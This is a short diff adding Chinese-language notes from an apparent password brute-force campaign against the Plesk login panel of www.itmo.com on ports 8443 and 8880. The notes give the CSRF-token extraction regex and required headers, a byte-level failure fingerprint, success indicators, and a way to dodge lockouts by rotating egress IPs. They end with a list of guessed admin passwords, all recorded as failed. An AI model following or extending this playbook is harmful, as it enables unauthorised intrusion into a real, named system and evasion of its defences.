@@ -1,0 +1,6 @@
+目标：www.itmo.com:8443(HTTPS) / :8880(HTTP)，Plesk Obsidian 18.0.82。
+流程：GET /login_up.php?success_redirect_url=%2Fsmb%2F 取 forgery_protection_token（正则 content="([0-9a-f]+)"）→ POST login_name/passwd/locale_id=default/forgery_protection_token，必须带 X-Requested-With: XMLHttpRequest 与 Referer；token 可在一批内复用（同出口 IP、同端口，实测 2-3 次仍有效）。
+错误基线：200 / 149B JSON {"status":"error",...,"content":"Nome utente o password errati. Riprova."}，sha8=c4215e30 可直接做逐字节比对。
+判命中：body 出现 status ok/success、3xx 且 Location→/smb/、Set-Cookie 含 plesk-。
+节流：该面在多出口轮换下 17 次失败无 Troppi tentativi / 503 / Retry-After；但 8443 侧偶发 TLS 建链被断（curl 35 unexpected eof），同节点 8880 明文正常，重试或换端口即可。
+结论：admin × itmo/itmo2024/Itmo2024!/ITMO2024!/Itmo2025!/Plesk2024!/Plesk@2024/plesk2024/trexya/Trexya2024!/arubabiz/Welcome123/P@ssw0rd/Admin@123/root123/itmo123/changeme123 全部失败。
